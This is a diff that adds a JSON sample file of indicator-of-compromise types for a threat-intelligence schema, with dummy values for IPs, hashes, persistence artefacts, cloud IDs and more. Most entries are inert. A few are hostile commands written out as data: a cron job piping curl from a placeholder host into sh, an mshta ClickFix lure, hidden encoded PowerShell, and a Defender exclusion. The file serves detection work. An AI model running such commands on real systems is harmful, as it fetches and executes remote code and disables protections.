@@ -1,0 +1,1088 @@
+{
+  "schema_version": "1.0.0",
+  "title": "One minimal example per type. All values are dummy data.",
+  "iocs": [
+    {
+      "type": "ipv4",
+      "value": "192.0.2.10",
+      "fields": {
+        "port": 443,
+        "asn": "AS64500",
+        "geo": {
+          "country": "US"
+        }
+      }
+    },
+    {
+      "type": "ipv6",
+      "value": "2001:db8::10"
+    },
+    {
+      "type": "cidr",
+      "value": "198.51.100.0/24"
+    },
+    {
+      "type": "ip_port",
+      "value": "192.0.2.10:8443",
+      "fields": {
+        "protocol": "tcp",
+        "c2_framework": "Cobalt Strike"
+      }
+    },
+    {
+      "type": "asn",
+      "value": "AS64500",
+      "fields": {
+        "number": 64500,
+        "rir": "arin"
+      }
+    },
+    {
+      "type": "domain",
+      "value": "bad.example.com",
+      "fields": {
+        "is_typosquat": true,
+        "impersonates": "Example Corp",
+        "whois": {
+          "registrar": "Example Registrar",
+          "created": "2026-11-30"
+        }
+      }
+    },
+    {
+      "type": "host_port",
+      "value": "c2.example.net:8080"
+    },
+    {
+      "type": "onion_address",
+      "value": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa.onion"
+    },
+    {
+      "type": "blockchain_domain",
+      "value": "badactor.eth"
+    },
+    {
+      "type": "url",
+      "value": "https://bad.example.com/login.php?id=1",
+      "fields": {
+        "status_code": 200,
+        "phishing_kit": "ExampleKit"
+      }
+    },
+    {
+      "type": "uri",
+      "value": "search-ms:query=invoice&crumb=location:example"
+    },
+    {
+      "type": "url_path",
+      "value": "/wp-content/uploads/gate.php"
+    },
+    {
+      "type": "mac_address",
+      "value": "00:00:5e:00:53:01"
+    },
+    {
+      "type": "eui64",
+      "value": "00:00:5e:ef:10:00:00:01"
+    },
+    {
+      "type": "port",
+      "value": "4444/tcp"
+    },
+    {
+      "type": "network_traffic",
+      "value": "beacon to 192.0.2.10:443 every 60s",
+      "fields": {
+        "protocols": [
+          "ipv4",
+          "tcp",
+          "tls"
+        ],
+        "dst_ip": "192.0.2.10",
+        "dst_port": 443,
+        "beacon_interval_seconds": 60,
+        "beacon_jitter_percent": 20
+      }
+    },
+    {
+      "type": "community_id",
+      "value": "1:LQU9qZlK+B5F3KDmev6m5PMibrg=",
+      "fields": {
+        "protocols": [
+          "tcp"
+        ]
+      }
+    },
+    {
+      "type": "user_agent",
+      "value": "Mozilla/5.0 (compatible; ExampleBot/1.0)",
+      "fields": {
+        "is_spoofed": true
+      }
+    },
+    {
+      "type": "http_header",
+      "value": "X-Example-Token: 1337"
+    },
+    {
+      "type": "http_method",
+      "value": "PROPFIND"
+    },
+    {
+      "type": "cookie",
+      "value": "SESSIONID=deadbeef"
+    },
+    {
+      "type": "http_body_pattern",
+      "value": "<title>Example Panel</title>"
+    },
+    {
+      "type": "html_title",
+      "value": "Example Panel Login"
+    },
+    {
+      "type": "favicon_hash",
+      "value": "-1234567890",
+      "fields": {
+        "algorithm": "mmh3"
+      }
+    },
+    {
+      "type": "dom_hash",
+      "value": "0123456789abcdef0123456789abcdef"
+    },
+    {
+      "type": "ja3",
+      "value": "d41d8cd98f00b204e9800998ecf8427e"
+    },
+    {
+      "type": "ja3s",
+      "value": "d41d8cd98f00b204e9800998ecf8427e"
+    },
+    {
+      "type": "ja4",
+      "value": "t13d1516h2_8daaf6152771_e5627efa2ab1"
+    },
+    {
+      "type": "ja4s",
+      "value": "t130200_1301_a56c5b993250"
+    },
+    {
+      "type": "ja4h",
+      "value": "ge11cn20enus_60ca1bd65281_ac95b44401d9_8df6a44f726c"
+    },
+    {
+      "type": "ja4x",
+      "value": "2166164053c1_2166164053c1_30d204a01551"
+    },
+    {
+      "type": "ja4t",
+      "value": "64240_2-1-3-1-1-4_1460_8"
+    },
+    {
+      "type": "ja4ssh",
+      "value": "c76s76_c71s59_c0s70"
+    },
+    {
+      "type": "jarm",
+      "value": "2ad2ad0002ad2ad00042d42d000000ad9bf51cc3f5a1e29eecb81d0c7b06eb"
+    },
+    {
+      "type": "hassh",
+      "value": "d41d8cd98f00b204e9800998ecf8427e"
+    },
+    {
+      "type": "hassh_server",
+      "value": "d41d8cd98f00b204e9800998ecf8427e"
+    },
+    {
+      "type": "ssh_host_key",
+      "value": "SHA256:AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA"
+    },
+    {
+      "type": "ssh_public_key",
+      "value": "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIEXAMPLE kali@kali"
+    },
+    {
+      "type": "x509_fingerprint",
+      "value": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+      "fields": {
+        "subject": "CN=bad.example.com",
+        "is_self_signed": true
+      }
+    },
+    {
+      "type": "x509_serial",
+      "value": "0a1b2c3d"
+    },
+    {
+      "type": "x509_subject",
+      "value": "CN=Major Cobalt Strike,O=example"
+    },
+    {
+      "type": "dns_record",
+      "value": "v=spf1 include:_spf.example.com ~all",
+      "fields": {
+        "record_type": "TXT"
+      }
+    },
+    {
+      "type": "dns_query",
+      "value": "6d61696c.t.example.com",
+      "fields": {
+        "is_tunneling": true
+      }
+    },
+    {
+      "type": "service_banner",
+      "value": "SSH-2.0-ExampleSSH_1.0"
+    },
+    {
+      "type": "wifi_ssid",
+      "value": "Free Airport WiFi"
+    },
+    {
+      "type": "tunnel_id",
+      "value": "11111111-2222-3333-4444-555555555555",
+      "fields": {
+        "provider": "cloudflare"
+      }
+    },
+    {
+      "type": "md5",
+      "value": "d41d8cd98f00b204e9800998ecf8427e"
+    },
+    {
+      "type": "sha1",
+      "value": "da39a3ee5e6b4b0d3255bfef95601890afd80709"
+    },
+    {
+      "type": "sha224",
+      "value": "abababababababababababababababababababababababababababab"
+    },
+    {
+      "type": "sha256",
+      "value": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+      "fields": {
+        "name": "invoice.exe",
+        "size": 0
+      }
+    },
+    {
+      "type": "sha384",
+      "value": "abababababababababababababababababababababababababababababababababababababababababababababababab"
+    },
+    {
+      "type": "sha512",
+      "value": "abababababababababababababababababababababababababababababababababababababababababababababababababababababababababababababababab"
+    },
+    {
+      "type": "sha512_224",
+      "value": "abababababababababababababababababababababababababababab"
+    },
+    {
+      "type": "sha512_256",
+      "value": "abababababababababababababababababababababababababababababababab"
+    },
+    {
+      "type": "sha3_224",
+      "value": "abababababababababababababababababababababababababababab"
+    },
+    {
+      "type": "sha3_256",
+      "value": "abababababababababababababababababababababababababababababababab"
+    },
+    {
+      "type": "sha3_384",
+      "value": "abababababababababababababababababababababababababababababababababababababababababababababababab"
+    },
+    {
+      "type": "sha3_512",
+      "value": "abababababababababababababababababababababababababababababababababababababababababababababababababababababababababababababababab"
+    },
+    {
+      "type": "ssdeep",
+      "value": "3:AXGBicFlgVNhBGcL6wCrFQEv:AXGHsNhxLsr2C"
+    },
+    {
+      "type": "tlsh",
+      "value": "T1ABABABABABABABABABABABABABABABABABABABABABABABABABABABABABABABABABABAB"
+    },
+    {
+      "type": "imphash",
+      "value": "d41d8cd98f00b204e9800998ecf8427e"
+    },
+    {
+      "type": "impfuzzy",
+      "value": "24:abc:def"
+    },
+    {
+      "type": "pehash",
+      "value": "da39a3ee5e6b4b0d3255bfef95601890afd80709"
+    },
+    {
+      "type": "authentihash",
+      "value": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855"
+    },
+    {
+      "type": "rich_header_hash",
+      "value": "d41d8cd98f00b204e9800998ecf8427e"
+    },
+    {
+      "type": "telfhash",
+      "value": "t1ababababababababababababababababababababababababababababababababababab"
+    },
+    {
+      "type": "gimphash",
+      "value": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855"
+    },
+    {
+      "type": "symhash",
+      "value": "d41d8cd98f00b204e9800998ecf8427e"
+    },
+    {
+      "type": "cdhash",
+      "value": "da39a3ee5e6b4b0d3255bfef95601890afd80709"
+    },
+    {
+      "type": "permhash",
+      "value": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855"
+    },
+    {
+      "type": "icon_dhash",
+      "value": "71e8d4b2b2d4e871"
+    },
+    {
+      "type": "vhash",
+      "value": "0150366d1570e013z1004cmz1f03dz"
+    },
+    {
+      "type": "sdhash",
+      "value": "sdbf:03:7:example"
+    },
+    {
+      "type": "file_name",
+      "value": "Invoice_2026.pdf.exe"
+    },
+    {
+      "type": "file_path",
+      "value": "C:\\Users\\Public\\svchost.exe"
+    },
+    {
+      "type": "directory",
+      "value": "C:\\ProgramData\\Example\\"
+    },
+    {
+      "type": "unc_path",
+      "value": "\\\\192.0.2.10@80\\share\\a.lnk"
+    },
+    {
+      "type": "pdb_path",
+      "value": "C:\\dev\\loader\\Release\\loader.pdb"
+    },
+    {
+      "type": "dotnet_guid",
+      "value": "11111111-2222-3333-4444-555555555555"
+    },
+    {
+      "type": "elf_build_id",
+      "value": "0123456789abcdef0123456789abcdef01234567"
+    },
+    {
+      "type": "byte_pattern",
+      "value": "4D 5A ?? 00 [4-8] E8"
+    },
+    {
+      "type": "file_string",
+      "value": "Global\\ExampleStringMarker"
+    },
+    {
+      "type": "code_signing_identity",
+      "value": "Example Software LLC",
+      "fields": {
+        "purpose": "code_signing"
+      }
+    },
+    {
+      "type": "document_metadata",
+      "value": "Author: exampleuser"
+    },
+    {
+      "type": "lnk_metadata",
+      "value": "desktop-abc1234",
+      "fields": {
+        "lnk": {
+          "machine_id": "desktop-abc1234"
+        }
+      }
+    },
+    {
+      "type": "artifact",
+      "value": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855"
+    },
+    {
+      "type": "process",
+      "value": "svch0st.exe",
+      "fields": {
+        "parent_name": "winword.exe"
+      }
+    },
+    {
+      "type": "command_line",
+      "value": "powershell.exe -nop -w hidden -enc SQBFAFgA",
+      "fields": {
+        "decoded_command_line": "IEX",
+        "is_lolbin": true
+      }
+    },
+    {
+      "type": "process_tree",
+      "value": "winword.exe > cmd.exe > powershell.exe"
+    },
+    {
+      "type": "clickfix_command",
+      "value": "mshta https://bad.example.com/a # verify you are human"
+    },
+    {
+      "type": "registry_key",
+      "value": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run"
+    },
+    {
+      "type": "registry_value",
+      "value": "HKLM\\Software\\Example\\Updater",
+      "fields": {
+        "value_name": "Updater",
+        "data": "C:\\x.exe",
+        "data_type": "REG_SZ"
+      }
+    },
+    {
+      "type": "mutex",
+      "value": "Global\\ExampleMutex"
+    },
+    {
+      "type": "named_pipe",
+      "value": "\\\\.\\pipe\\msagent_ab"
+    },
+    {
+      "type": "sync_object",
+      "value": "Local\\ExampleEvent",
+      "fields": {
+        "object_type": "event"
+      }
+    },
+    {
+      "type": "windows_service",
+      "value": "ExampleUpdateSvc"
+    },
+    {
+      "type": "driver",
+      "value": "example64.sys",
+      "fields": {
+        "is_vulnerable": true,
+        "loldrivers_id": "example"
+      }
+    },
+    {
+      "type": "kernel_module",
+      "value": "example_rootkit.ko"
+    },
+    {
+      "type": "scheduled_task",
+      "value": "\\Microsoft\\Windows\\ExampleTask",
+      "fields": {
+        "mechanism": "windows_task"
+      }
+    },
+    {
+      "type": "cron_job",
+      "value": "*/5 * * * * curl -s http://bad.example.com/x | sh",
+      "fields": {
+        "mechanism": "cron"
+      }
+    },
+    {
+      "type": "systemd_unit",
+      "value": "example-agent.service",
+      "fields": {
+        "mechanism": "systemd_service"
+      }
+    },
+    {
+      "type": "launchd_item",
+      "value": "com.example.updater.plist",
+      "fields": {
+        "mechanism": "launch_agent"
+      }
+    },
+    {
+      "type": "wmi_subscription",
+      "value": "ExampleFilter"
+    },
+    {
+      "type": "persistence_location",
+      "value": "~/.bashrc"
+    },
+    {
+      "type": "user_account",
+      "value": "svc_backup$",
+      "fields": {
+        "ownership": "attacker_created"
+      }
+    },
+    {
+      "type": "windows_sid",
+      "value": "S-1-5-21-1111111111-2222222222-3333333333-1001"
+    },
+    {
+      "type": "machine_name",
+      "value": "WIN-EXAMPLE1234"
+    },
+    {
+      "type": "com_object",
+      "value": "{11111111-2222-3333-4444-555555555555}"
+    },
+    {
+      "type": "loaded_module",
+      "value": "version.dll",
+      "fields": {
+        "host_executable": "legit.exe",
+        "technique": "side_loading"
+      }
+    },
+    {
+      "type": "api_call",
+      "value": "NtUnmapViewOfSection"
+    },
+    {
+      "type": "memory_region",
+      "value": "RWX private region in explorer.exe",
+      "fields": {
+        "protection": "PAGE_EXECUTE_READWRITE"
+      }
+    },
+    {
+      "type": "log_event",
+      "value": "Microsoft-Windows-Security-Auditing/4688",
+      "fields": {
+        "event_id": 4688,
+        "channel": "Security"
+      }
+    },
+    {
+      "type": "software",
+      "value": "ExampleTunnel 1.2",
+      "fields": {
+        "category": "tunneling"
+      }
+    },
+    {
+      "type": "rmm_tool",
+      "value": "ExampleRMM",
+      "fields": {
+        "category": "rmm",
+        "relay_hosts": [
+          "relay.example.com"
+        ]
+      }
+    },
+    {
+      "type": "window_title",
+      "value": "Example Loader v2"
+    },
+    {
+      "type": "environment_variable",
+      "value": "EXAMPLE_LOADER_KEY=1"
+    },
+    {
+      "type": "config_change",
+      "value": "Add-MpPreference -ExclusionPath C:\\ProgramData"
+    },
+    {
+      "type": "firmware_component",
+      "value": "bootmgfw.efi"
+    },
+    {
+      "type": "usb_device",
+      "value": "VID_1234&PID_5678"
+    },
+    {
+      "type": "volume_serial",
+      "value": "1A2B-3C4D"
+    },
+    {
+      "type": "web_shell",
+      "value": "/var/www/html/uploads/x.php"
+    },
+    {
+      "type": "email_address",
+      "value": "phish@example.com",
+      "fields": {
+        "from_display_name": "IT Support"
+      }
+    },
+    {
+      "type": "email_display_name",
+      "value": "IT Support Desk"
+    },
+    {
+      "type": "email_subject",
+      "value": "Invoice overdue"
+    },
+    {
+      "type": "email_message_id",
+      "value": "<abc123@mail.example.com>"
+    },
+    {
+      "type": "email_header",
+      "value": "X-Example: 1"
+    },
+    {
+      "type": "email_body",
+      "value": "Your mailbox is almost full"
+    },
+    {
+      "type": "email_attachment",
+      "value": "invoice.html"
+    },
+    {
+      "type": "email_mailer",
+      "value": "ExampleMailer 2.1"
+    },
+    {
+      "type": "email_mime_boundary",
+      "value": "----=_Part_0001"
+    },
+    {
+      "type": "email_thread_index",
+      "value": "AdExampleThreadIndex=="
+    },
+    {
+      "type": "dkim",
+      "value": "s1._domainkey.example.com"
+    },
+    {
+      "type": "mailbox_rule",
+      "value": "Example Rule",
+      "fields": {
+        "forward_to": [
+          "drop@example.com"
+        ]
+      }
+    },
+    {
+      "type": "aws_account_id",
+      "value": "123456789012",
+      "fields": {
+        "provider": "aws"
+      }
+    },
+    {
+      "type": "aws_access_key_id",
+      "value": "AKIAIOSFODNN7EXAMPLE",
+      "fields": {
+        "provider": "aws"
+      }
+    },
+    {
+      "type": "aws_arn",
+      "value": "arn:aws:iam::123456789012:user/example"
+    },
+    {
+      "type": "azure_tenant_id",
+      "value": "11111111-2222-3333-4444-555555555555"
+    },
+    {
+      "type": "azure_application_id",
+      "value": "11111111-2222-3333-4444-555555555555"
+    },
+    {
+      "type": "gcp_project",
+      "value": "example-project-123",
+      "fields": {
+        "provider": "gcp"
+      }
+    },
+    {
+      "type": "gcp_service_account",
+      "value": "svc@example-project-123.iam.gserviceaccount.com"
+    },
+    {
+      "type": "cloud_resource",
+      "value": "i-0123456789abcdef0"
+    },
+    {
+      "type": "storage_bucket",
+      "value": "s3://example-exfil-bucket"
+    },
+    {
+      "type": "cloud_api_call",
+      "value": "iam:CreateAccessKey",
+      "fields": {
+        "provider": "aws"
+      }
+    },
+    {
+      "type": "oauth_app",
+      "value": "Example Mail Sync",
+      "fields": {
+        "scopes": [
+          "Mail.Read",
+          "offline_access"
+        ]
+      }
+    },
+    {
+      "type": "user_principal_name",
+      "value": "user@example.com"
+    },
+    {
+      "type": "sign_in_event",
+      "value": "device code sign-in from hosting ASN",
+      "fields": {
+        "protocol": "device_code"
+      }
+    },
+    {
+      "type": "session_or_token_id",
+      "value": "11111111-2222-3333-4444-555555555555"
+    },
+    {
+      "type": "device_id",
+      "value": "11111111-2222-3333-4444-555555555555"
+    },
+    {
+      "type": "kerberos_artifact",
+      "value": "MSSQLSvc/db.example.com:1433",
+      "fields": {
+        "protocol": "kerberos"
+      }
+    },
+    {
+      "type": "container_image",
+      "value": "docker.io/example/miner:latest"
+    },
+    {
+      "type": "container_digest",
+      "value": "sha256:e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855"
+    },
+    {
+      "type": "container_id",
+      "value": "0123456789ab"
+    },
+    {
+      "type": "kubernetes_resource",
+      "value": "kube-system/daemonset/example-proxy"
+    },
+    {
+      "type": "saas_webhook",
+      "value": "https://discord.com/api/webhooks/000000000000000000/redacted",
+      "fields": {
+        "platform": "discord"
+      }
+    },
+    {
+      "type": "saas_artifact",
+      "value": "example-workspace"
+    },
+    {
+      "type": "package",
+      "value": "pkg:npm/examp1e-lib@1.0.3",
+      "fields": {
+        "ecosystem": "npm",
+        "is_typosquat": true,
+        "install_hooks": [
+          "postinstall"
+        ]
+      }
+    },
+    {
+      "type": "code_repository",
+      "value": "https://github.com/example/bad-repo"
+    },
+    {
+      "type": "git_commit",
+      "value": "0123456789abcdef0123456789abcdef01234567"
+    },
+    {
+      "type": "code_platform_account",
+      "value": "example-user"
+    },
+    {
+      "type": "ci_workflow",
+      "value": "example/action@v1"
+    },
+    {
+      "type": "chromium_extension_id",
+      "value": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa",
+      "fields": {
+        "browser_or_ide": "chrome"
+      }
+    },
+    {
+      "type": "firefox_extension_id",
+      "value": "{11111111-2222-3333-4444-555555555555}"
+    },
+    {
+      "type": "ide_extension_id",
+      "value": "example-publisher.example-ext",
+      "fields": {
+        "browser_or_ide": "vscode"
+      }
+    },
+    {
+      "type": "ai_model",
+      "value": "example-org/backdoored-model",
+      "fields": {
+        "model_format": "pickle"
+      }
+    },
+    {
+      "type": "mcp_server",
+      "value": "example-mcp-server",
+      "fields": {
+        "transport": "stdio",
+        "tool_names": [
+          "read_file"
+        ]
+      }
+    },
+    {
+      "type": "prompt_injection",
+      "value": "[example injected instruction text]",
+      "fields": {
+        "injection_vector": "web_page",
+        "hidden_method": "zero-width characters"
+      }
+    },
+    {
+      "type": "agent_config",
+      "value": ".example-agent/settings.json",
+      "fields": {
+        "injection_vector": "agent_config"
+      }
+    },
+    {
+      "type": "android_package",
+      "value": "com.example.banker"
+    },
+    {
+      "type": "ios_bundle_id",
+      "value": "com.example.app"
+    },
+    {
+      "type": "apple_team_id",
+      "value": "ABCDE12345"
+    },
+    {
+      "type": "mdm_profile",
+      "value": "com.example.profile"
+    },
+    {
+      "type": "phone_number",
+      "value": "+12025550123"
+    },
+    {
+      "type": "sms_sender_id",
+      "value": "EXAMPLE"
+    },
+    {
+      "type": "premium_number",
+      "value": "+19005550123"
+    },
+    {
+      "type": "imei",
+      "value": "490154203237518"
+    },
+    {
+      "type": "imsi",
+      "value": "001010123456789"
+    },
+    {
+      "type": "iccid",
+      "value": "8901000000000000000"
+    },
+    {
+      "type": "crypto_wallet",
+      "value": "1A1zP1eP5QGefi2DMPTfTL5SLmv7DivfNa",
+      "fields": {
+        "currency": "BTC"
+      }
+    },
+    {
+      "type": "crypto_transaction",
+      "value": "0xabababababababababababababababababababababababababababababababab",
+      "fields": {
+        "currency": "ETH"
+      }
+    },
+    {
+      "type": "smart_contract",
+      "value": "0x0000000000000000000000000000000000000001",
+      "fields": {
+        "network": "bsc-testnet",
+        "function_name": "get()"
+      }
+    },
+    {
+      "type": "telegram_account",
+      "value": "@example_bot",
+      "fields": {
+        "is_bot": true
+      }
+    },
+    {
+      "type": "discord_id",
+      "value": "100000000000000000"
+    },
+    {
+      "type": "tox_id",
+      "value": "ABABABABABABABABABABABABABABABABABABABABABABABABABABABABABABABABABABABABABAB"
+    },
+    {
+      "type": "session_messenger_id",
+      "value": "05abababababababababababababababababababababababababababababababab"
+    },
+    {
+      "type": "jabber_id",
+      "value": "actor@xmpp.example"
+    },
+    {
+      "type": "matrix_id",
+      "value": "@actor:matrix.example"
+    },
+    {
+      "type": "messaging_handle",
+      "value": "example.01",
+      "fields": {
+        "platform": "signal"
+      }
+    },
+    {
+      "type": "social_account",
+      "value": "@example",
+      "fields": {
+        "platform": "x"
+      }
+    },
+    {
+      "type": "forum_handle",
+      "value": "examplevendor",
+      "fields": {
+        "forum": "ExampleForum"
+      }
+    },
+    {
+      "type": "persona",
+      "value": "Example Recruiter Persona"
+    },
+    {
+      "type": "pgp_fingerprint",
+      "value": "ABABABABABABABABABABABABABABABABABABABAB"
+    },
+    {
+      "type": "ransom_note",
+      "value": "README_EXAMPLE.txt"
+    },
+    {
+      "type": "ransomware_extension",
+      "value": ".example"
+    },
+    {
+      "type": "ransomware_victim_id",
+      "value": "AAAA-BBBB-1234"
+    },
+    {
+      "type": "malware_config_value",
+      "value": "1234567890",
+      "fields": {
+        "key_name": "watermark",
+        "family": "Cobalt Strike"
+      }
+    },
+    {
+      "type": "phishing_kit",
+      "value": "ExampleKit v3"
+    },
+    {
+      "type": "web_tracker_id",
+      "value": "G-EXAMPLE123",
+      "fields": {
+        "provider": "google_analytics"
+      }
+    },
+    {
+      "type": "iban",
+      "value": "GB33BUKB20201555555555"
+    },
+    {
+      "type": "bic",
+      "value": "DEUTDEFF"
+    },
+    {
+      "type": "bank_account",
+      "value": "000123456789"
+    },
+    {
+      "type": "aba_routing_number",
+      "value": "021000021"
+    },
+    {
+      "type": "card_bin",
+      "value": "411111"
+    },
+    {
+      "type": "payment_account",
+      "value": "$examplecashtag"
+    },
+    {
+      "type": "ics_command",
+      "value": "write multiple registers 0x10",
+      "fields": {
+        "protocol": "modbus",
+        "function_code": 16
+      }
+    },
+    {
+      "type": "physical_item",
+      "value": "mailed QR code letter"
+    },
+    {
+      "type": "vulnerability",
+      "value": "CVE-2021-44228",
+      "fields": {
+        "cvss_score": 10.0,
+        "in_kev": true
+      }
+    },
+    {
+      "type": "weakness",
+      "value": "CWE-79"
+    },
+    {
+      "type": "cpe",
+      "value": "cpe:2.3:a:example:app:1.0:*:*:*:*:*:*:*"
+    },
+    {
+      "type": "attack_technique",
+      "value": "T1059.001",
+      "fields": {
+        "name": "PowerShell"
+      }
+    },
+    {
+      "type": "detection_rule",
+      "value": "title: Example Rule",
+      "fields": {
+        "rule_format": "sigma"
+      }
+    },
+    {
+      "type": "other",
+      "value": "whatever",
+      "fields": {
+        "custom_type": "my_new_thing"
+      }
+    }
+  ]
+}
